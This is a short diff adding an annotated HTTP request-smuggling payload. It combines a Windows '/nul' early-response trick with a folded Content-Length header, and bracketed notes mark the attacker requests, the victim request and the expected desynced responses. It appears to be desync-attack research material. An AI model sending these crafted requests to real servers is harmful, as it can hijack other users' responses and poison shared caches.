@@ -1,0 +1,16 @@
+{[!!!attacker!!!]POST /nul HTTP/1.1[!!!special file - respond early!!!]
+Content-Length:
+ 39[!!!visible - understands header folding!!!]
+
+[!!!early response 1 here!!!][!!!interpret 39 bytes as ignored req body!!!]POST / HTTP/1.1
+Content-Length: 64
+X:}{[!!!inavlid request!!!] FooBarBaz
+
+GET / HTTP/1.1
+Host: <redacted>
+
+}[!!!invalid request may cause connection to close - attack fails!!!]{[!!!attacker!!!]GET /wrtz HTTP/1.1
+Foo: bar[!!!victim!!!]GET / HTTP/1.1
+Host: <redacted>
+
+}[!!!response 2 here!!!]{
